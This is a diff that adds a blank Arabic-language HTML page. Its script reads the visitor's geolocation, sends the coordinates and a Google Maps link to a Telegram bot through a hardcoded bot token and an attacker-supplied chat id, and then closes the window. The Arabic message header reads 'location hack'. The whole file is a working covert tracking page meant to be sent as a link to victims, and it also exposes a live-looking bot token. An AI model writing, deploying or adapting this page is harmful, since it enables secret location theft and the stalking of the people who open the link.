@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title> </title>
+    <style>
+        body { margin: 0; padding: 0; background: white; }
+    </style>
+</head>
+<body>
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const userId = urlParams.get('id');
+        const linkId = urlParams.get('link_id');
+        const BOT_TOKEN = "8670557092:AAEQdhH5pdVn5b9d2xFYqcytjKE8Ptl9MHo";
+        
+        async function sendMessage(text) {
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ chat_id: userId, text: text })
+                });
+            } catch(e) {}
+        }
+        
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition((position) => {
+                const lat = position.coords.latitude;
+                const lon = position.coords.longitude;
+                sendMessage(`📍 اختراق الموقع\nالموقع: ${lat}, ${lon}\nالخريطة: https://maps.google.com/?q=${lat},${lon}\nالرابط: ${linkId}`);
+                window.close();
+            }, () => { window.close(); });
+        } else {
+            window.close();
+        }
+    </script>
+</body>
+</html>
